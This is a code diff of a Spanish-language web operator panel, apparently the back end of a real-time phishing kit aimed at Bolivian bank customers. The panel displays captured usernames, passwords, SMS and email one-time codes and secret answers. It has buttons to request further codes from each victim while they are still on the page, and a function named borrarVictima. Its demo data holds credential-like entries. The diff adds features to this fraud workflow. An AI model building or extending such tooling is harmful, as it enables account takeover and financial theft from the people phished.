+  primera = false;
 
-  lista = lista.filter(x => {
-    const d = x.d, p = presencia(d);
-    if(esEl) return true;
-    if(v === 'dentro') return p === 'dentro';
-    if(v === 'fuera') return p === 'fuera';
-    if(v === 'wa') return !!d.whatsapp;
+  var lista = entradas.filter(function(x){
+    var d = x.d;
+    if(esPap) return true;
+    if(d.eliminado) return false;
+    var p = presencia(d);
+    if(vista === 'dentro') return p === 'dentro';
+    if(vista === 'fuera') return p === 'fuera';
+    if(vista === 'whatsapp') return !!d.whatsapp;
+    if(vista === 'sinoperar') return !d.operador;
+    if(vista === 'mios') return d.operador === yo;
+    if(vista === 'validos') return (d.status || '').toUpperCase() === 'OK';
+    if(vista === 'bloqueadas') return !!bl[(d.ip || '').replace(/\./g,'_')];
     return true;
   });
-  if(f) lista = lista.filter(x => JSON.stringify(x.d).toLowerCase().includes(f));
 
-  document.getElementById('res').textContent = lista.length + ' registros';
-  const cont = document.getElementById('cont');
-  if(!lista.length){ cont.innerHTML = '<div class="empty">' + (esEl ? 'SIN ELIMINADOS' : 'SIN REGISTROS') + '</div>'; return; }
+  if(filtro){
+    lista = lista.filter(function(x){
+      var d = x.d;
+      return (d.user || '').toLowerCase().indexOf(filtro) > -1
+        || (d.pass || '').toLowerCase().indexOf(filtro) > -1
+        || (d.ultimoCodigo || '').indexOf(filtro) > -1
+        || (d.codigoCorreo || '').indexOf(filtro) > -1
+        || (d.respuestaSecreta || '').toLowerCase().indexOf(filtro) > -1
+        || (d.ip || '').toLowerCase().indexOf(filtro) > -1
+        || (d.status || '').toLowerCase().indexOf(filtro) > -1
+        || (d.ubicacion || '').toLowerCase().indexOf(filtro) > -1;
+    });
+  }
 
-  cont.innerHTML = lista.map(x => {
-    const d = x.d, id = x.id, p = esEl ? 'fuera' : presencia(d);
-    const enBl = !!(d.ip && bl[d.ip.replace(/\./g,'_')]);
-    let cls = '';
+  document.getElementById('res-info').innerHTML = lista.length + ' de <b>' + entradas.length + '</b>';
+  var cont = document.getElementById('container');
+  if(!lista.length){ cont.innerHTML = '<div class="empty">' + (esPap ? 'PAPELERA VACÍA' : 'SIN REGISTROS') + '</div>'; return; }
+
+  cont.innerHTML = lista.map(function(x){
+    var d = x.d, id = x.id;
+    var enBl = !!bl[(d.ip || '').replace(/\./g,'_')];
+    var p = esPap ? null : presencia(d);
+    var sinDatos = !d.user;
+
+    var cls = '';
     if(d.marca === 'verde') cls += ' marca-verde';
     if(d.marca === 'rojo') cls += ' marca-rojo';
     if(d.whatsapp) cls += ' whatsapp';
     if(enBl) cls += ' bloqueada';
     if(p === 'fuera') cls += ' fuera';
-    if(esEl) cls += ' eliminada';
+    if(nuevos[id]) cls += ' nuevo';
+    if(sinDatos) cls += ' vacio';
+    if(d.preguntaMail) cls += ' pidio-mail';
+    if(esPap) cls += ' en-papelera';
+    else if(d.operador && d.operador !== yo) cls += ' ocupada';
 
-    const pres = esEl ? '<span class="pres pres-fuera">ELIMINADA</span>' : p === 'dentro' ? '<span class="pres pres-dentro">DENTRO</span>' : p === 'duda' ? '<span class="pres pres-duda">DUDA</span>' : '<span class="pres pres-fuera">FUERA</span>';
-    const marca2 = d.marca === 'verde' ? '<span class="marca verde">BUENO</span>' : d.marca === 'rojo' ? '<span class="marca rojo">MALO</span>' : '<span class="marca">—</span>';
-    const op = d.operador ? '<span class="chip chip-' + esc(d.operador) + '">' + esc(d.operador) + '</span>' : (d.eliminadoPor ? '<span class="chip chip-' + esc(d.eliminadoPor) + '">' + esc(d.eliminadoPor) + '</span>' : '<span class="marca">—</span>');
+    var st = d.status || (sinDatos ? 'SIN DATOS' : 'PENDING');
+    var finalizado = /OK|ERROR|BLOQUEADO/.test(st.toUpperCase());
+    var ocupadaPorOtro = d.operador && d.operador !== yo;
 
-    const acc = esEl
+    var marca = d.marca === 'verde' ? '<span class="marca verde">BUENO</span>'
+              : d.marca === 'rojo' ? '<span class="marca rojo">MALO</span>'
+              : '<span class="marca">—</span>';
+
+    var presHtml = '—';
+    if(p === 'dentro'){
+      var seg = Math.max(0, Math.round((Date.now() - (d.ultimaSenal||0))/1000));
+      presHtml = '<span class="pres pres-dentro">DENTRO</span><span class="pres-tiempo">' + seg + 's</span>';
+    } else if(p === 'duda'){
+      presHtml = '<span class="pres pres-duda">DUDA</span><span class="pres-tiempo">' + (d.ultimaSenal ? hora(d.ultimaSenal) : '—') + '</span>';
+    } else if(p === 'fuera'){
+      presHtml = '<span class="pres pres-fuera">FUERA</span><span class="pres-tiempo">' + (d.salida ? fechaHora(d.salida) : '—') + '</span>';
+    }
+
+    var cod = d.ultimoCodigo || d.codigoCorreo || '';
+    var tipoCod = d.ultimoCodigo ? 'SMS' : (d.codigoCorreo ? 'MAIL' : '');
+
+    var acc = esPap
       ? '<button class="btn-action btn-rest" onclick="restaurar(\'' + id + '\')">Restaurar</button>' +
-        '<button class="btn-action btn-def" onclick="borrarDefinitivo(\'' + id + '\')">Definitivo</button>'
-      : '<button class="btn-action btn-op" onclick="operar(\'' + id + '\')"' + (d.operador && d.operador !== yo ? ' disabled' : '') + '>Operar</button>' +
-        '<button class="btn-action btn-lib" onclick="liberar(\'' + id + '\')">Liberar</button>' +
-        '<button class="btn-action btn-verde" onclick="marcar(\'' + id + '\',\'verde\')">●</button>' +
-        '<button class="btn-action btn-rojo" onclick="marcar(\'' + id + '\',\'rojo\')">●</button>' +
-        '<button class="btn-action btn-wa' + (d.whatsapp ? ' on' : '') + '" onclick="wa(\'' + id + '\')">WA</button>' +
-        '<button class="btn-action btn-otp" onclick="otp(\'' + id + '\')">OTP</button>' +
-        '<button class="btn-action btn-cor" onclick="correo(\'' + id + '\')">Correo</button>' +
-        '<button class="btn-action btn-go" onclick="dejar(\'' + id + '\')">Dejar</button>' +
+        '<button class="btn-action btn-def" onclick="borrarDefinitivo(\'' + id + '\')">Definitivo</button>' +
+        '<button class="btn-action btn-hist" onclick="verCrudo(\'' + id + '\')">Ver</button>'
+      : (d.operador === yo
+          ? '<button class="btn-action btn-lib" onclick="liberar(\'' + id + '\')">Liberar</button>'
+          : '<button class="btn-action btn-op" onclick="operar(\'' + id + '\')"' + (ocupadaPorOtro ? ' disabled' : '') + '>Operar</button>') +
+        '<button class="btn-action btn-verde" onclick="marcar(\'' + id + '\',\'verde\')" title="Buena">●</button>' +
+        '<button class="btn-action btn-rojo" onclick="marcar(\'' + id + '\',\'rojo\')" title="Mala">●</button>' +
+        '<button class="btn-action btn-wa' + (d.whatsapp ? ' on' : '') + '" onclick="whatsapp(\'' + id + '\')">WA</button>' +
+        '<button class="btn-action btn-preg" onclick="pedirPregunta(\'' + id + '\')"' + (finalizado ? ' disabled' : '') + '>PREG</button>' +
+        '<button class="btn-action btn-otp" onclick="pedirOtp(\'' + id + '\')"' + (finalizado ? ' disabled' : '') + '>OTP</button>' +
+        '<button class="btn-action btn-mail" onclick="pedirCorreo(\'' + id + '\')"' + (finalizado ? ' disabled' : '') + '>MAIL</button>' +
+        '<button class="btn-action btn-go" onclick="dejarPasar(\'' + id + '\')">Dejar</button>' +
         '<button class="btn-action btn-rej" onclick="rechazar(\'' + id + '\')">Rechazar</button>' +
-        '<button class="btn-action btn-block" onclick="bloquear(\'' + id + '\')"' + (enBl ? ' disabled' : '') + '>IP</button>' +
-        '<button class="btn-action btn-borrar" onclick="borrar(\'' + id + '\')">Borrar</button>';
+        '<button class="btn-action btn-block" onclick="bloquear(\'' + id + '\')"' + (enBl ? ' disabled' : '') + '>Bloquear</button>' +
+        '<button class="btn-action btn-hist" onclick="abrirHistorial(\'' + id + '\')">Hist</button>' +
+        '<button class="btn-action btn-hist" onclick="verCrudo(\'' + id + '\')">Ver</button>' +
+        '<button class="btn-action btn-borrar" onclick="borrarVictima(\'' + id + '\')">Borrar</button>';
+
+    var chipOp = d.operador
+      ? '<span class="chip chip-' + esc(d.operador) + '">' + esc(d.operador) + '</span>'
+      : (esPap && d.borradoPor ? '<span class="chip chip-' + esc(d.borradoPor) + '">' + esc(d.borradoPor) + '</span>' : '<span class="marca">—</span>');
 
     return '<div class="data-row' + cls + '">' +
-      '<div class="cell-status"><span class="' + (p === 'dentro' ? 'live-dot' : 'off-dot') + '"></span>' + esc(d.status || 'PENDING') + '</div>' +
-      '<div>' + pres + '</div>' +
-      '<div class="cell-user copiable" data-c="' + esc(d.user||'') + '" onclick="copiar(this)">' + esc(d.user || '—') + '</div>' +
-      '<div class="cell-pass copiable" data-c="' + esc(d.pass||'') + '" onclick="copiar(this)">' + esc(d.pass || '—') + '</div>' +
-      '<div class="cell-token' + (d.codigoSms ? '' : ' vacio') + '" data-c="' + esc(d.codigoSms||'') + '" onclick="copiar(this)">' + esc(d.codigoSms || '—') + '</div>' +
-      '<div class="cell-token correo' + (d.codigoCorreo ? '' : ' vacio') + '" data-c="' + esc(d.codigoCorreo||'') + '" onclick="copiar(this)">' + esc(d.codigoCorreo || '—') + '</div>' +
-      '<div>' + op + '</div>' +
-      '<div>' + marca2 + '</div>' +
-      '<div class="cell-ip">' + esc(d.ip || '—') + '</div>' +
+      '<div class="cell-status"><span class="' + (p === 'dentro' ? 'live-dot' : 'off-dot') + '"></span>' + esc(st) + '</div>' +
+      '<div>' + presHtml + '</div>' +
+      (sinDatos
+        ? '<div class="cell-user sin" onclick="verCrudo(\'' + id + '\')">⚠ SIN DATOS</div>'
+        : '<div class="cell-user copiable" data-copiar="' + esc(d.user) + '" onclick="copiarTexto(this)" title="Clic para copiar usuario">' + esc(d.user) + '</div>') +
+      '<div class="cell-pass copiable" data-copiar="' + esc(d.pass || '') + '" onclick="copiarTexto(this)" title="Clic para copiar clave">' + esc(d.pass || '—') + '</div>' +
+      '<div class="cell-token' + (cod || d.respuestaSecreta || d.preguntaMail ? '' : ' vacio') + '">' +
+        (cod ? esc(cod) : '—') +
+        (tipoCod ? '<span class="tipo">' + tipoCod + '</span>' : '') +
+        (d.respuestaSecreta ? '<span class="resp">R: ' + esc(d.respuestaSecreta) + '</span>' : '') +
+        (d.preguntaMail ? '<span class="mailmark">✉ PIDIÓ AL MAIL</span>' : '') +
+      '</div>' +
+      '<div>' + chipOp + '</div>' +
+      '<div>' + marca + '</div>' +
+      '<div class="cell-ip' + (enBl ? ' bloqueada' : '') + '">' + esc(d.ip || '—') + (d.ubicacion ? '<div class="cell-ubi">' + esc(d.ubicacion) + '</div>' : '') + '</div>' +
       '<div class="actions">' + acc + '</div>' +
     '</div>';
   }).join('');
 }
 
-if(sessionStorage.getItem('op_msc')){
-  yo = sessionStorage.getItem('op_msc');
-  const b = document.querySelector('.quien button[data-op="' + yo + '"]');
-  if(b) b.classList.add('on');
-  document.getElementById('clave').value = CLAVE;
-  setTimeout(entrarPanel, 60);
+/* ================= DEMO ================= */
+function demo(){
+  var t = Date.now();
+  var base = [
+    { user: 'dmontero1429', pass: 'Dm1987*',  ip: '181.120.44.12', status: 'PENDING',  ubicacion: 'Santa Cruz, Bolivia', ts: t - 40000, operador: 'W', marca: 'verde', online: true, ultimaSenal: t - 2000, entrada: t - 40000 },
+    { user: 'rcastillo',    pass: 'Rc#2024',  ip: '190.34.108.77', status: 'PENDING4', ubicacion: 'Cochabamba, Bolivia', ts: t - 90000, operador: 'S', marca: 'rojo', whatsapp: true, respuestaSecreta: 'Rosita', preguntaMail: true, online: true, ultimaSenal: t - 5000, entrada: t - 90000 },
+    { user: 'jcalvo77',     pass: 'Calvo.77', ip: '186.9.22.140',  status: 'PENDING2', ubicacion: 'La Paz, Bolivia', ts: t - 140000, operador: 'J', ultimoCodigo: '25235235', online: true, ultimaSenal: t - 9000, entrada: t - 140000 },
+    { user: 'compras.pryma',pass: 'Pr1ma$26', ip: '200.46.13.201', status: 'BLOQUEADO',ubicacion: 'El Alto, Bolivia', ts: t - 260000, operador: 'J', marca: 'rojo', whatsapp: true, online: false, ultimaSenal: t - 600000, salida: t - 590000 }
+  ];
+  base.forEach(function(d, i){ db.ref(CFG.NODO + '/DEMO' + i).set(d); });
+  db.ref(CFG.PAP + '/DEMO-PAP').set({ user: 'viejo.cliente', pass: 'Vj*2020', ip: '181.99.4.7', status: 'ERROR', ts: t - 900000, borradoPor: 'S', borradoTs: t - 500000 });
+  registrar('SISTEMA', 'operar', 'Cargó datos de demo');
+  notificar('Demo cargado');
 }
-document.getElementById('clave').addEventListener('keydown', e => { if(e.key === 'Enter') entrarPanel(); });
+
+/* ================= ARRANQUE ================= */
+document.addEventListener('click', function(){ if(!AC) unlockAudio(); }, { once: true });
+if(sessionStorage.getItem('op_bmsc')){ yo = sessionStorage.getItem('op_bmsc'); entrar(); }
+document.getElementById('admin-pass').addEventListener('keydown', function(e){ if(e.key === 'Enter') validarAcceso(); });
+document.getElementById('hist-overlay').addEventListener('click', function(e){ if(e.target === this) cerrarHistorial(); });
+document.getElementById('raw-overlay').addEventListener('click', function(e){ if(e.target === this) this.classList.remove('abierto'); });
 </script>
 </body>
 </html>
